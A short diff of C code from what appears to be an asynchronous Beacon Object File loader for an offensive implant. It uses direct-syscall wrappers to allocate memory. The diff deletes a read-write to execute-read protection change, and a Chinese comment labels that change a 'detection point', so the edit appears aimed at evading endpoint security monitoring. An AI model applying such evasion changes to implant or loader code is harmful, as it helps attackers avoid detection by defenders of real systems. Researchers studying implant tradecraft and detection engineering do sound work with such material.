@@ -126,12 +126,8 @@ DWORD WINAPI AsyncBofThreadProc(LPVOID lpParameter)
     SIZE_T szMf = MAP_FUNCTIONS_SIZE;
     ctx->mapFunctions = NULL;
     NtAllocateVirtualMemory_SYSCALL(NtCurrentProcess(), (PVOID*)&ctx->mapFunctions, 0, &szMf, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
-    if (ctx->mapFunctions) {
-        PVOID pBase = ctx->mapFunctions;
-        SIZE_T sz = MAP_FUNCTIONS_SIZE;
-        ULONG oldProt;
-        NtProtectVirtualMemory_SYSCALL(NtCurrentProcess(), &pBase, &sz, PAGE_EXECUTE_READ, &oldProt);
-    }
+    /* mapFunctions 只需可读写：不要做 RW -> RX 的保护属性变更（检测点） */
+
     if (!ctx->mapFunctions) {
         CleanupSections(ctx->mapSections, MAX_SECTIONS);
         ctx->state = ASYNC_BOF_STATE_FINISHED;
